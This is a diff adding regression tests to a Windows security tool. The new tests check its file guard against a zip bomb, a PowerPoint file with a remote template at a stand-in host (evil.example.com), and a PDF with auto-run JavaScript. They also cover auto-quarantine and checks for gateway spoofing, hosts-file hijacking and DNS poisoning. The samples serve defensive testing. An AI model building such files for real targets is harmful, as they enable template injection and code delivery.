@@ -1,6 +1,6 @@
 # -*- coding: utf-8 -*-
 """免费增强单元/回归测试（临时目录，无破坏性；不触碰 live 任务与设置）。"""
-import io, json, os, shutil, struct, sys, tempfile, time, zipfile, xml.etree.ElementTree as ET
+import io, json, os, shutil, struct, sys, tempfile, threading, time, zipfile, xml.etree.ElementTree as ET
 
 DEV = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
 ROOT = tempfile.mkdtemp(prefix="sf-free-test-")
@@ -944,6 +944,174 @@ try:
           and _oh[0]["risk_hint"][0] == "risk" and _oh[0]["source"] == "其他登录点", _oh[:1])
 finally:
     _pst.collect_hijack_points = _orig_hp
+
+# ---------------- v2027.1.2.3 网络情报：域名 / 官方地址核验 / 离线 IP 归属地 ----------------
+print("== network intel: domain / official / offline geo (v2027.1.2.3) ==")
+import netintel as _ni
+import geodb as _gd
+check("geodb available & loads offline db", _gd.available())
+_g1 = _gd.lookup("8.8.8.8")
+_g2 = _gd.lookup("223.5.5.5")
+_g3 = _gd.lookup("192.168.1.1")
+check("geodb public lookup returns country+isp", _g1.get("ok") and "美国" in _g1.get("region_zh", "") and bool(_g1.get("isp")), _g1.get("region_zh"))
+check("geodb China lookup returns city+isp", _g2.get("ok") and "中国" in _g2.get("region_zh", "") and "杭州" in _g2.get("region_zh", "") and bool(_g2.get("isp")), _g2.get("region_zh"))
+check("geodb reserved range not a real location", (not _g3.get("ok")) or "Reserved" in _g3.get("region", ""), _g3.get("region_zh"))
+check("netintel vendor matching",
+      _ni.vendor_from_signer("Google LLC") == "google" and _ni.vendor_from_signer("Microsoft Corporation") == "microsoft"
+      and _ni.vendor_from_domain("update.googleapis.com") == "google" and _ni.vendor_from_domain("notgoogle.com") == ""
+      and _ni.vendor_from_domain("microsoft.com.evil.cn") == "" and _ni.vendor_from_domain("www.qq.com") == "tencent")
+_f1 = _ni.enrich_flow({"rip": "8.8.8.8", "ip_scope": "public", "level": "clean", "signer_cn": "Google LLC"}, {"8.8.8.8": ["dns.google"]})
+check("official match detected", _f1["official_status"] == "official" and _f1["domain"] == "dns.google" and _f1["geo_ok"] and not _f1["geo_highlight"], (_f1["official_status"], _f1["domain"]))
+_f2 = _ni.enrich_flow({"rip": "8.8.8.8", "ip_scope": "public", "level": "high", "signer_cn": "Google LLC"}, {"8.8.8.8": ["www.microsoft.com"]})
+check("publisher-domain mismatch flagged + geo highlight", _f2["official_status"] == "mismatch" and _f2["geo_highlight"] is True and "非发布者" in _f2["official_zh"], _f2["official_zh"][:40])
+_f3 = _ni.enrich_flow({"rip": "223.5.5.5", "ip_scope": "public", "level": "clean", "signer_cn": "Google LLC"}, {"223.5.5.5": ["cdn.example.com"]})
+check("unknown domain -> unofficial with geo", _f3["official_status"] == "unofficial" and "中国" in _f3["geo_region"], (_f3["official_status"], _f3["geo_region"]))
+_f4 = _ni.enrich_flow({"rip": "1.1.1.1", "ip_scope": "public", "level": "clean", "signer_cn": ""}, {})
+check("no dns record -> domain unknown + geo present", _f4["official_status"] == "unknown" and _f4["domain"] == "" and bool(_f4["geo_region"]), (_f4["official_status"], _f4["geo_region"]))
+_f5 = _ni.enrich_flow({"rip": "192.168.1.1", "ip_scope": "private", "level": "high", "signer_cn": ""}, {})
+check("private ip not geolocated / no highlight", _f5["geo_ok"] is False and "内网" in _f5["geo_region"] and _f5["geo_highlight"] is False, _f5["geo_region"])
+_nm_src = open(os.path.join(DEV, "app", "netmon.py"), encoding="utf-8", errors="replace").read()
+check("netmon carries signer_cn & ip_scope", '"signer_cn": f.get("signer_cn", "")' in _nm_src and '"ip_scope": f.get("ip_scope", "")' in _nm_src)
+_appjs2 = open(os.path.join(DEV, "app", "web", "app.js"), encoding="utf-8", errors="replace").read()
+check("network UI shows domain/official/geo", all(k in _appjs2 for k in ("rdom", "rgeo", "官方地址核验", "IP 位置（离线库）")))
+
+# ---------------- v2027.1.3.1 深度文件检测（压缩包炸弹 / PPT·Office 注入 / PDF 脚本）+ 打开前自动隔离 + 弹窗 ----------------
+print("== deep file guard + auto quarantine + popup + public-network defense (v2027.1.3.1) ==")
+_dd = os.path.join(ROOT, "deepfg"); os.makedirs(_dd)
+_zb = os.path.join(_dd, "bomb.zip")
+with zipfile.ZipFile(_zb, "w", compression=zipfile.ZIP_DEFLATED, compresslevel=9) as _z:
+    _z.writestr("zeros.bin", b"\x00" * (40 * 1024 * 1024))
+_r = fileguard._static_analyze(_zb, sig_result={"kind": "unknown"})
+check("zip bomb detected (FG041) high/critical", any(x["rule_id"] == "FG041" for x in _r["reasons"]) and _r["level"] in ("high", "critical"),
+      (_r["level"], [x["rule_id"] for x in _r["reasons"]]))
+_pp = os.path.join(_dd, "invoice.pptx")
+with zipfile.ZipFile(_pp, "w") as _z:
+    _z.writestr("[Content_Types].xml", "<Types/>")
+    _z.writestr("ppt/presentation.xml", "<p:presentation/>")
+    _z.writestr("ppt/slides/_rels/slide1.xml.rels",
+                '<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+                '<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" '
+                'Target="http://evil.example.com/t.dotm" TargetMode="External"/></Relationships>')
+    _z.writestr("ppt/embeddings/oleObject1.bin", b"\xd0\xcf\x11\xe0" + b"x" * 64)
+_r2 = fileguard._static_analyze(_pp, sig_result={"kind": "unknown"})
+check("pptx embedded object + remote template -> FG042/FG043 high+",
+      any(x["rule_id"] == "FG042" for x in _r2["reasons"]) and any(x["rule_id"] == "FG043" for x in _r2["reasons"])
+      and _r2["level"] in ("high", "critical"), (_r2["level"], [x["rule_id"] for x in _r2["reasons"]]))
+_pp2 = os.path.join(_dd, "clean.pptx")
+with zipfile.ZipFile(_pp2, "w") as _z:
+    _z.writestr("[Content_Types].xml", "<Types/>")
+    _z.writestr("ppt/presentation.xml", "<p:presentation/>")
+_r2b = fileguard._static_analyze(_pp2, sig_result={"kind": "unknown"})
+check("clean pptx stays clean", _r2b["level"] == "clean" and not any(x["rule_id"] in ("FG042", "FG043") for x in _r2b["reasons"]),
+      (_r2b["level"], [x["rule_id"] for x in _r2b["reasons"]]))
+_ep = os.path.join(_dd, "evil.pdf")
+open(_ep, "wb").write(b"%PDF-1.7\n1 0 obj << /Type /Catalog /OpenAction 2 0 R >> endobj\n2 0 obj << /S /JavaScript /JS app.alert(1) >> endobj\n%%EOF")
+_r3 = fileguard._static_analyze(_ep, sig_result={"kind": "unknown"})
+check("pdf with JavaScript/OpenAction -> FG045 high", any(x["rule_id"] == "FG045" for x in _r3["reasons"]) and _r3["level"] in ("high", "critical"),
+      (_r3["level"], [x["rule_id"] for x in _r3["reasons"]]))
+_op = os.path.join(_dd, "ok.pdf")
+open(_op, "wb").write(b"%PDF-1.4\n1 0 obj << /Type /Catalog >> endobj\n%%EOF")
+_r3b = fileguard._static_analyze(_op, sig_result={"kind": "unknown"})
+check("clean pdf stays clean", _r3b["level"] == "clean" and not any(x["rule_id"] == "FG045" for x in _r3b["reasons"]), _r3b["level"])
+
+# 打开前自动隔离（在隔离测试根下验证移动→回调→还原）
+_qroot2 = os.path.join(ROOT, "q2"); _qidx2 = os.path.join(_qroot2, "index.json")
+_old_root2, _old_idx2, _old_lock2 = quarantine.ROOT, quarantine.INDEX, quarantine._lockdown
+quarantine.ROOT, quarantine.INDEX = _qroot2, _qidx2
+quarantine._lockdown = lambda path: None
+try:
+    _watch = os.path.join(ROOT, "watch2"); os.makedirs(_watch)
+    _got = []
+    _fg = fileguard.FileGuard(on_finding=lambda res: _got.append(res), run_defender=False, scan_roots=[_watch])
+    _fg.scan_now(baseline=True)
+    _b2 = os.path.join(_watch, "资料.zip")
+    with zipfile.ZipFile(_b2, "w", compression=zipfile.ZIP_DEFLATED, compresslevel=9) as _z:
+        _z.writestr("a.bin", b"\x00" * (40 * 1024 * 1024))
+    _fg.scan_now(False); time.sleep(0.7); _q2 = _fg.scan_now(False)
+    for _p in _q2:
+        _fg._process_path(_p)
+    check("auto quarantine moves high-risk file before open", (not os.path.exists(_b2)) and len(_got) == 1
+          and bool((_got[0].get("auto_quarantine") or {}).get("ok")) and _fg.auto_quarantined == 1,
+          (os.path.exists(_b2), len(_got), _fg.status().get("auto_quarantined")))
+    check("auto quarantine adds FG050 reason + keeps original path", bool(_got) and any(
+        x["rule_id"] == "FG050" for x in _got[0]["reasons"]) and os.path.normcase(_got[0]["path"]) == os.path.normcase(_b2),
+          [x["rule_id"] for x in _got[0]["reasons"]] if _got else "")
+    _qi = quarantine.list_items()
+    check("auto quarantine entry recorded with hash", len(_qi) == 1 and _qi[0]["source"] == "fileguard-auto" and len(_qi[0]["sha256"]) == 64)
+    _rr = quarantine.restore(_qi[0]["id"]) if _qi else {}
+    check("auto quarantine can be restored (user choice)", bool(_rr.get("ok")) and os.path.isfile(_b2), _rr.get("msg"))
+finally:
+    quarantine.ROOT, quarantine.INDEX = _old_root2, _old_idx2
+    quarantine._lockdown = _old_lock2
+
+check("quarantine allows office/pdf types", all(x in quarantine.ALLOWED_EXTS for x in (".pptx", ".pdf", ".docx", ".xlsx", ".docm")))
+_qsrc = open(os.path.join(DEV, "app", "quarantine.py"), encoding="utf-8", errors="replace").read()
+check("quarantine allowed exts source updated", '".pptx"' in _qsrc and '".pdf"' in _qsrc)
+
+# 公共网络安全防护（纯函数判定，不碰真实网络）
+import netguard as _ng
+_clean = {"gateway_ip": "192.168.1.1", "gateway_mac": "aa-bb-cc-dd-ee-01", "gateway_macs": ["aa-bb-cc-dd-ee-01"],
+          "dns": ["192.168.1.1"], "ipv4": ["192.168.1.23"], "ssid": "CafeWiFi",
+          "wifi": {"ssid": "CafeWiFi", "auth": "WPA2-个人"}, "proxy": {"enable": False, "server": "", "pac": ""},
+          "firewall": [{"name": "Domain", "enabled": True}, {"name": "Public", "enabled": True}]}
+_e1 = _ng.evaluate(dict(_clean), None, "", {})
+check("netguard clean network -> ok", _e1["risk"] == "ok" and not _e1["findings"], _e1["risk"])
+_e2 = _ng.evaluate(dict(_clean), {"gateway_mac": "aa-bb-cc-dd-ee-99", "dns": ["192.168.1.1"]}, "", {})
+check("netguard gateway MAC change -> NG001 high", _e2["risk"] == "high" and any(f["rule_id"] == "NG001" for f in _e2["findings"]),
+      [(f["rule_id"], f["level"]) for f in _e2["findings"]])
+_e3 = _ng.evaluate(dict(_clean, gateway_macs=["aa-bb-cc-dd-ee-01", "aa-bb-cc-dd-ee-02"]), None, "", {})
+check("netguard multiple MACs for gateway -> NG001 high", _e3["risk"] == "high" and any(f["rule_id"] == "NG001" for f in _e3["findings"]))
+_e4 = _ng.evaluate(dict(_clean), None, "1.2.3.4 www.microsoft.com\n", {})
+check("netguard hosts hijack -> NG002 high", _e4["risk"] == "high" and any(f["rule_id"] == "NG002" and f["level"] == "high" for f in _e4["findings"]))
+_e5 = _ng.evaluate(dict(_clean), None, "", {"dns.google": ["1.2.3.4"]})
+check("netguard DNS cache poisoning -> NG002 high", _e5["risk"] == "high" and any("投毒" in f["title"] for f in _e5["findings"]))
+_e6 = _ng.evaluate(dict(_clean, wifi={"ssid": "FreeWiFi", "auth": "开放"}, proxy={"enable": True, "server": "10.0.0.5:8080", "pac": "http://x/p.pac"},
+                        firewall=[{"name": "Public", "enabled": False}]), None, "", {})
+check("netguard open wifi / proxy / firewall -> medium findings", _e6["risk"] == "medium" and
+      all(any(f["rule_id"] == r for f in _e6["findings"]) for r in ("NG003", "NG004", "NG005")),
+      [f["rule_id"] for f in _e6["findings"]])
+_ngsrc = open(os.path.join(DEV, "app", "netguard.py"), encoding="utf-8", errors="replace").read()
+check("netguard is local-defense only (disconnect/harden/trust)", all(k in _ngsrc for k in ("def disconnect_now", "def harden_firewall", "def trust_current", "Disable-NetAdapter", "BlockScanPorts")))
+_svs = open(os.path.join(DEV, "app", "server.py"), encoding="utf-8", errors="replace").read()
+check("server integrates popup + netguard APIs", all(k in _svs for k in ("/api/prompt/decision", "/api/netguard/scan", "/api/netguard/action", "_netguard_event", "_fileguard_on_result")))
+
+# 弹窗调度器 + 原生弹窗辅助脚本
+import alertpopup as _ap
+_pm = _ap.PopupManager(os.path.join(DEV, "app"), os.path.join(ROOT, "data"), on_decision=lambda k, a, c: {"ok": True})
+check("popup manager unavailable w/o python -> submit empty", _pm.submit("x", {}, "t", "h", ["l"], [{"id": "ok"}], port=1, token="t") == "")
+check("popup manager unknown ticket rejected", _pm.decide("nope", "ok").get("ok") is False)
+_pm2 = _ap.PopupManager(os.path.join(DEV, "app"), os.path.join(ROOT, "data"), on_decision=lambda k, a, c: {"ok": True},
+                        helper_python=sys.executable)
+_seen = []
+_hold = threading.Event()
+def _fake_popen(*a, **kw):
+    _seen.append(a[0] if a else kw.get("args"))
+    class _P:
+        def wait(self_inner):
+            _hold.wait(5.0)
+            return 0
+    return _P()
+_ap_orig_popen = _ap.subprocess.Popen
+_ap.subprocess.Popen = _fake_popen
+try:
+    _tk = _pm2.submit("fileguard_auto", {"entry_id": "e1"}, "t", "h", ["l"], [{"id": "restore"}, {"id": "keep", "default": True}],
+                      port=1, token="tk")
+    time.sleep(0.15)
+    check("popup manager queues & launches helper", bool(_tk) and len(_seen) == 1 and _pm2.shown == 1, (_tk, _seen))
+    check("popup manager payload has port/token/buttons", os.path.isfile(os.path.join(ROOT, "data", "popup_%s.json" % _tk)))
+    _d = _pm2.decide(_tk, "restore")
+    check("popup manager decision callback ok", bool(_d.get("ok")) and _pm2.last_decision.get("action") == "restore")
+    check("popup manager cleans payload after decision", not os.path.isfile(os.path.join(ROOT, "data", "popup_%s.json" % _tk)))
+    _hold.set()
+finally:
+    _ap.subprocess.Popen = _ap_orig_popen
+_apsrc = open(os.path.join(DEV, "app", "alert_prompt.py"), encoding="utf-8", errors="replace").read()
+check("alert prompt is topmost Win32 window w/ decision POST", "WS_EX_TOPMOST" in _apsrc and "/api/prompt/decision" in _apsrc and "SilverFoxAlertPromptWnd" in _apsrc)
+_h = open(os.path.join(DEV, "app", "web", "index.html"), encoding="utf-8", errors="replace").read()
+_gjs = open(os.path.join(DEV, "app", "web", "guardpages.js"), encoding="utf-8", errors="replace").read()
+_fjs = open(os.path.join(DEV, "app", "web", "features.js"), encoding="utf-8", errors="replace").read()
+check("UI shows public-network guard card", all(k in _h for k in ("ngCard", "公共网络安全检查", "断网隔离", "恢复网络")) and "ngRender" in _gjs)
+check("UI shows auto-quarantine text for deep file guard", "压缩包炸弹" in _fjs and "已自动隔离" in _fjs and "PPT·Office 注入" in _fjs)
 
 print("\nRESULT:", "ALL PASS" if not fails else ("FAILURES: " + ", ".join(fails)))
 shutil.rmtree(ROOT, ignore_errors=True)
